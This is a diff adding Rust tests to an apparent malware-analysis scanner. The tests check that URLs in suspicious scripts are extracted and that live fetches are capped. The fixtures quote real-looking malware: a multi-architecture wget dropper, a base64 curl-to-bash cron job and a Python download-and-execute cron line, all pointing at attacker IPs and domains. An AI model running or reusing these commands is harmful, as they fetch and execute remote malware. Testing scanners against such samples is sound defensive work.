@@ -434,3 +434,138 @@ fn public_ip_agrees_with_the_fetch_ssrf_floor() {
         assert!(public_ip(ip(public)), "{public} is public");
     }
 }
+
+/// Multi-arch shell dropper URLs expanded by fletch pass scan's explicit-fetch
+/// filter (even with architecture suffixes like `.x86_64`), while the live URL
+/// fetch cap bounds how many are downloaded and records overflow as
+/// `BudgetExceeded`.
+#[test]
+fn expanded_multiarch_shell_urls_are_selected_and_capped_at_url_budget() {
+    use fletch::fetch::{Fetch, Fetched, Request};
+    use std::sync::Arc;
+    use std::sync::atomic::Ordering;
+
+    struct ServingUrls {
+        requests: Arc<AtomicUsize>,
+    }
+
+    impl Fetch for ServingUrls {
+        fn send(&self, request: &Request<'_>) -> Result<Fetched, FetchError> {
+            self.requests.fetch_add(1, Ordering::SeqCst);
+            Ok(Fetched {
+                bytes: format!("payload for {}", request.url).into_bytes(),
+                final_url: request.url.to_owned(),
+                status: 200,
+                headers: Vec::new(),
+                redirects: Vec::new(),
+            })
+        }
+    }
+
+    let script = br#"#!/bin/sh
+A=$(uname -m);B=;case $A in x86_64|amd64)A=x86_64;;i?86)A=x86;;armv7*)A=armv7l;;armv6*)A=armv6l;;aarch64|arm64)A=aarch64;;mips*)A=mips;B=mipsel;;ppc*)A=powerpc;;esac;for X in $A $B;do wget -qO /dev/.sp http://45.61.169.12:48180/spider.$X;done
+"#;
+    let discovery = find::references_in_bytes(script, "dropper.sh");
+
+    let sha = "a".repeat(64);
+    let report = report_of(&serde_json::json!([{
+        "id": 0,
+        "path": "dropper.sh",
+        "depth": 0,
+        "file_type": "shell",
+        "sha256": sha,
+        "size": script.len(),
+    }]));
+    let requests = Arc::new(AtomicUsize::new(0));
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(ServingUrls {
+            requests: Arc::clone(&requests),
+        }),
+        cache: super::offline::cache(),
+    }));
+    let policy = FetchPolicy::parse_follow("references").unwrap();
+    assert_eq!(policy.max_url_fetches, DEFAULT_MAX_URL_FETCHES);
+    let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+
+    let mut dropped = 0;
+    let selected = session.select(&sha, discovery.references, &mut dropped);
+    let selected_urls: Vec<&str> = selected.iter().map(locator).collect();
+    for arch in [
+        "x86_64", "x86", "armv7l", "armv6l", "aarch64", "mips", "powerpc", "mipsel",
+    ] {
+        let expected = format!("http://45.61.169.12:48180/spider.{arch}");
+        assert!(
+            selected_urls.contains(&expected.as_str()),
+            "missing expanded URL in scan selection {expected}; got {selected_urls:?}"
+        );
+    }
+    assert!(
+        !selected_urls.iter().any(|u| u.contains('$')),
+        "unexpanded template URL must not be selected: {selected_urls:?}"
+    );
+    assert_eq!(selected.len(), 8);
+
+    let (records, _notice) = session.fetch_class(FetchClass::Urls, &selected, &sha);
+    let fetched = records
+        .iter()
+        .filter(|r| matches!(r.outcome, Outcome::Ok))
+        .count();
+    let capped: Vec<_> = records
+        .iter()
+        .filter(|r| matches!(r.outcome, Outcome::BudgetExceeded))
+        .collect();
+    assert_eq!(
+        requests.load(Ordering::SeqCst),
+        DEFAULT_MAX_URL_FETCHES,
+        "transport must receive exactly DEFAULT_MAX_URL_FETCHES live requests"
+    );
+    assert_eq!(
+        fetched, DEFAULT_MAX_URL_FETCHES,
+        "live URL fetches must stop at DEFAULT_MAX_URL_FETCHES ({DEFAULT_MAX_URL_FETCHES}); records={records:?}"
+    );
+    assert_eq!(
+        capped.len(),
+        selected.len() - DEFAULT_MAX_URL_FETCHES,
+        "overflow URLs must be recorded as BudgetExceeded; records={records:?}"
+    );
+    assert!(
+        capped.iter().all(|r| r
+            .coverage
+            .iter()
+            .any(|c| matches!(c, Coverage::BudgetExceeded { .. }))),
+        "BudgetExceeded records must attach Coverage::BudgetExceeded"
+    );
+}
+
+#[test]
+fn crontab_base64_and_inline_python_urls_are_selected_for_fetch() {
+    let crontab = br#"* * * * * root echo Y3VybCAtZnNTTCBodHRwOi8vMjA5LjE0MS41OC4xNjYvYjJmNjI4L2Nyb25iLnNoCg==|base64 -d|bash|bash
+* * * * * root python -c "import urllib2; print urllib2.urlopen('http://ki\\s\\s.a-d\\og.t\\o\p/t.sh').read()" >.1;chmod +x .1;./.1
+"#;
+    let discovery = find::references_in_bytes(crontab, "crontab");
+    let sha = "b".repeat(64);
+    let report = report_of(&serde_json::json!([{
+        "id": 0,
+        "path": "crontab",
+        "depth": 0,
+        "file_type": "shell",
+        "sha256": sha,
+        "size": crontab.len(),
+    }]));
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(super::offline::Offline),
+        cache: super::offline::cache(),
+    }));
+    let policy = FetchPolicy::parse_follow("references").unwrap();
+    let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+    let mut dropped = 0;
+    let selected = session.select(&sha, discovery.references, &mut dropped);
+    let urls: Vec<&str> = selected.iter().map(locator).collect();
+    assert_eq!(
+        urls,
+        [
+            "http://209.141.58.166/b2f628/cronb.sh",
+            "http://kiss.a-dog.top/t.sh",
+        ]
+    );
+}
